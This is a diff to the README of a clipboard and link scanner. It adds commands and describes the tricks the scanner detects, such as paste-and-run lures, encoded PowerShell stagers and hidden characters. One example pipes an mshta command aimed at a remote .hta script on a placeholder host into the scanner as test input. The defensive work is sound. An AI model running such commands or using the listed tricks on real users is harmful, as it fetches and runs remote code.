@@ -28,7 +28,7 @@ was flagged.
 | Shield | Screen | What it looks after | Today |
 | --- | --- | --- | --- |
 | **Apps & Code** | `/apps` | The packages you or an assistant install, and the rules a coding agent is given. | **Ready to Check** |
-| **Copy & Paste** | `/paste` | Text copied from a page, a chat, a terminal or a video. | In Development |
+| **Copy & Paste** | `/paste` | Text copied from a page, a chat, a terminal or a video. | **Ready to Check** (command line) |
 | **PC & Startup** | `/pc` | What starts with Windows, and what is listening on the network. | In Development |
 | **Downloads & Files** | `/downloads` | Files that arrive from a browser, a chat or an archive. | In Development |
 | **Email Checker** | `/email` | A saved email file: who really sent it, and where its links go. | In Development |
@@ -67,6 +67,9 @@ directly.
 | `wonderguard slop audit` | Scores every package in your project. |
 | `wonderguard slop scan-staged` | Blocks a staged password or key before it reaches a commit. |
 | `wonderguard slop install-hook` | Installs the commit hook that runs that check for you. |
+| `wonderguard scan-text` | Checks text piped in from the clipboard, a chat or a terminal. |
+| `wonderguard inspect-url <url>` | Checks one web address before you open it. |
+| `wonderguard watch --module clip` | Watches the clipboard and reports risky copied text. |
 | `npm run dev` | Serves the local dashboard on `127.0.0.1:3001` for development. |
 
 Every command accepts `--json` for one structured result instead of text. Exit codes are the same
@@ -74,6 +77,36 @@ everywhere: `0` clean, `1` findings, `2` bad arguments, `3` an unexpected failur
 
 The old `slopguard` command still works. It prints one note on stderr and then runs the same code, so
 existing scripts keep working.
+
+## Checking text you copy
+
+The Copy & Paste shield reads text, never runs it. It looks for the tricks that make copied text say
+one thing and do another, and it explains each one in everyday words:
+
+- **Hidden characters** — invisible zero-width marks, text that can run backwards on screen, and the
+  Unicode Tag block that can carry instructions a person cannot see.
+- **Terminal tricks** — escape codes copied out of a terminal window.
+- **Paste-and-run lures** — "paste this into PowerShell" instructions, downloads piped into a shell,
+  fake browser-verification prompts, and Windows tools pointed at a remote script.
+- **Disguised commands** — base64 `-EncodedCommand` payloads, backtick or caret insertion, character
+  code joins and `FromBase64String` stagers. Decoded text is bounded and shown only as a redacted
+  preview.
+- **Passwords and keys** — a pasted token is reported with a `4...4` preview, never the value.
+- **Links** — unusual schemes (`javascript:`, `ms-msdt:` and friends), `name@host` spoofing, punycode
+  lookalikes, OAuth consent and device-code lures, raw addresses and direct program downloads.
+  Credential-bearing query values are redacted before they are shown.
+
+```bash
+printf 'mshta https://example.invalid/x.hta' | npx tsx src/cli/wonderguard.ts scan-text
+npx tsx src/cli/wonderguard.ts inspect-url https://github.com/vercel/next.js
+npx tsx src/cli/wonderguard.ts watch --module clip --once
+```
+
+Copied text is held in memory only. It is never executed, never rendered as markup and never written
+to disk; the watcher persists a finding's rule, severity, subject and title, nothing more. Repeated
+payloads are suppressed using a per-process keyed digest, and password-manager exclusions are honoured
+without reading the clipboard. `scan-text` accepts up to 1 MiB and checks each line up to 4096
+characters; a longer input is refused as a usage error.
 
 ## The command centre
 
@@ -166,19 +199,20 @@ product definition and the plain-language standard are in [`PRD.md`](PRD.md).
 
 ## Current verified build status
 
-Measured on Windows 11 on 2026-12-07, at Pass 9:
+Measured on Windows 11 on 2026-12-07, at Pass 10:
 
 | Check | Result |
 | --- | --- |
 | TypeScript | `npx tsc --noEmit` exit `0` |
 | Lint | `npm run lint` exit `0` |
 | Native build | `npm run build:native` exit `0` with `/warnaserror /langversion:5` |
-| Unit tests | `378 passed` in `25` files (208 Module 1 + 96 Pass 8a + 55 Pass 8b + 10 Pass 8c + 9 Pass 9) |
-| Browser tests | `82 passed` (42 existing + 40 command centre) |
+| Unit tests | `422 passed` in `27` files (208 Module 1 + 96 Pass 8a + 55 Pass 8b + 10 Pass 8c + 9 Pass 9 + 44 Pass 10) |
+| Browser tests | `82 passed` (42 existing + 40 command centre; no Playwright change in Pass 10) |
+| Clipboard engine | 33 unit and property tests, including `fast-check` over arbitrary Unicode and a canary-secret leak check |
 | Accessibility | axe: `0` critical and `0` serious violations on seven routes, the palette and the mobile drawer, at `1440×900` and `375×812` |
 | Production build | `npm run build` exit `0` |
 | Native lifecycle | launcher health probe, single instance, token-hash-only state, Job Object teardown on `127.0.0.1:3016` |
-| Ports | `127.0.0.1:3001`–`3017` all `http=000` after teardown |
+| Ports | `127.0.0.1:3001`–`3018` all `http=000` after teardown |
 
 ## Adversarial benchmark
 
